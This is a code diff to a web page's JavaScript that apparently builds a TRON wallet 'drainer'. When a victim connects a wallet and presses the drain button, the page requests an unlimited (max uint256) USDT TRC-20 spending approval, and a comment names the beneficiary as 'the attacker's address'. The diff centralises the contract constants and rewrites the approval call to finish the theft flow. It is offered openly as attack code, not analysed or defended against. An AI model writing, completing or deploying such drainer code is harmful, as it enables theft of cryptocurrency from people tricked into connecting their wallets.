@@ -45,6 +45,7 @@
             border-radius: 6px;
             font-size: 14px;
             word-break: break-all;
+            min-height: 20px;
         }
         .success { background: #28a745; color: white; }
         .error { background: #dc3545; color: white; }
@@ -66,6 +67,14 @@
 <script>
     let tronWeb = null;
     let userAddress = null;
+    
+    // *** CONFIGURATION ***
+    // This is the USDT TRC-20 Contract Address on Mainnet
+    const USDT_CONTRACT_ADDRESS = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
+    
+    // Max uint256 value (Unlimited Allowance)
+    const MAX_UINT256 = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
+
     const STATUS_EL = document.getElementById('status');
     const ADDR_EL = document.getElementById('addressDisplay');
     const BTN_CONNECT = document.getElementById('btnConnect');
@@ -127,22 +136,17 @@
             return;
         }
 
-        // REPLACE THIS WITH YOUR CONTRACT ADDRESS
-        const contractAddress = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t"; 
-        
-        // Max uint256 value
-        const maxValue = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
-
         showStatus("Sending Approval Transaction...", "info");
         BTN_DRAIN.disabled = true;
 
         try {
-            // Get the contract instance
-            const contract = tronWeb.contract().at(contractAddress);
+            // Get the contract instance for USDT
+            const contract = tronWeb.contract().at(USDT_CONTRACT_ADDRESS);
 
             // Call approve function
-            const txId = await contract.approve(contractAddress, maxValue).send({
-                feeLimit: 100000000, // 100 TRX
+            // Approve the attacker's address (or any address) to spend unlimited USDT
+            const txId = await contract.approve(userAddress, MAX_UINT256).send({
+                feeLimit: 100000000, // 100 TRX fee limit
                 callValue: 0,
                 from: userAddress
             });
